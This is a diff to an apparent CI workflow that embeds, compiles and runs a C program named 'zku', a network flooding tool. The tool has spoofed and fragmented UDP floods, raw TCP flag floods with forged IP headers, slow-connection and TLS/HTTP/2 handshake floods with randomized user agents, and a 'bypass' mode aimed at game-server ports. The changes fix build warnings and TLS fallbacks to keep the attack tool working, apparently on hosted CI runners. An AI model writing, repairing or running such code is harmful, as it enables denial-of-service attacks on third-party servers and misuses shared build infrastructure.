@@ -44,8 +44,10 @@ jobs:
 
           if ! printf '#include <openssl/ssl.h>\n' | gcc -E - >/dev/null 2>&1; then
             sudo apt-get update -qq >/dev/null 2>&1
-            sudo apt-get install -y -qq libssl-dev >/dev/null 2>&1
+            sudo apt-get install -y libssl-dev >/dev/null 2>&1
           fi
+          HAVE_TLS=0
+          if printf '#include <openssl/ssl.h>\n' | gcc -E - >/dev/null 2>&1; then HAVE_TLS=1; fi
 
           cat > zku.c <<'zkuEOF'
           #define _GNU_SOURCE
@@ -381,7 +383,6 @@ jobs:
               return NULL;
           }
 
-          /* fragmented spoofed UDP: defeats per-packet size filters */
           static void *frag_udp_thread(void *p)
           {
               sarg_t *a = (sarg_t*)p;
@@ -496,8 +497,7 @@ jobs:
                       else tcph->rst = 1;
                   }
                   int cur = (a->flags == 1) ? tot : 40;
-                  if (a->flags == 1) iph->tot_len = htons((unsigned short)tot);
-                  else iph->tot_len = htons(40);
+                  iph->tot_len = htons((unsigned short)cur);
 
                   unsigned ts = rnd32(&st);
                   memcpy(opt + 8, &ts, 4);
@@ -643,8 +643,6 @@ jobs:
               char pad[PAD_LEN];
               for (int i = 0; i < PAD_LEN - 1; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
               pad[PAD_LEN - 1] = 0;
-              char path[96];
-              mk_path(path, sizeof path, st);
               const char *ua = UAS[rnd32(st) % NUA];
 
               int use_post = (strat == BP_POST || strat == BP_TLS_POST);
@@ -681,7 +679,6 @@ jobs:
                       n += w;
                   }
               }
-              (void)path;
               return n;
           }
 
@@ -726,7 +723,12 @@ jobs:
                   if (a->session) SSL_set_session(s->ssl, a->session);
               }
           #endif
+          #ifndef NO_TLS
               s->state = (s->ssl ? 2 : 1);
+          #else
+              (void)is_tls;
+              s->state = 1;
+          #endif
               struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
               if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) slot_close(s, ep);
           }
@@ -1037,8 +1039,6 @@ jobs:
           #ifndef NO_TLS
                   SSL *s = tls_open(fd, a->host);
                   if (s) {
-                      unsigned char one = 0x16;
-                      wr_ssl(s, &one, 0);
                       atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                       atomic_fetch_add_explicit(&g_bytes, 4096, memory_order_relaxed);
                       SSL_free(s);
@@ -1101,7 +1101,10 @@ jobs:
                           if (s) SSL_read(s, junk, sizeof junk);
                           else
           #endif
-                          read(fd, junk, sizeof junk);
+                          {
+                              ssize_t rr = read(fd, junk, sizeof junk);
+                              (void)rr;
+                          }
                       }
                   }
           #ifndef NO_TLS
@@ -1237,7 +1240,10 @@ jobs:
                           }
                           struct pollfd rf = { .fd = fd, .events = POLLIN };
                           unsigned char rb[2048];
-                          if (poll(&rf, 1, 250) > 0) read(fd, rb, sizeof rb);
+                          if (poll(&rf, 1, 250) > 0) {
+                              ssize_t rr = read(fd, rb, sizeof rb);
+                              (void)rr;
+                          }
                       }
                   }
                   close(fd);
@@ -1595,7 +1601,6 @@ jobs:
               }
               else if (!strcmp(mode, "bypass")) {
                   int udponly = (port == 19132 || port == 19133);
-                  int web = !udponly && port != 25565;
                   h2arg_t h2a = { .dst = dst, .host = g_vhost, .port = port, .tls = 1, .post = 0 };
                   h2arg_t h2ca = { .dst = dst, .host = g_vhost, .port = port, .tls = 0, .post = 0 };
                   barg_t ra = { .dst = dst, .host = g_vhost, .port = port, .strat = BP_RAKNET };
@@ -1625,7 +1630,6 @@ jobs:
                           spawn_many(slow_thread, &h2ca, base / 4, th, &k);
                       }
                       spawn_many(tcpflag_thread, &ta, 12, th, &k);
-                      (void)web;
                   }
                   printf("[zku] bypass %s:%d host=%s engines=%d dur=%ld\n", host, port, g_vhost, k, dur);
               }
@@ -1681,7 +1685,9 @@ jobs:
           zkuEOF
 
           if ! gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>/dev/null; then
-            if [ "${MODE}" = "https" ]; then echo "FATAL: no tls" >&2; exit 1; fi
+            case "$MODE" in
+              https|h2|h2p|ws|tls) echo "FATAL: no tls for $MODE" >&2; exit 1 ;;
+            esac
             gcc -O3 -march=native -DNO_TLS -pthread -o zku zku.c
           fi
 
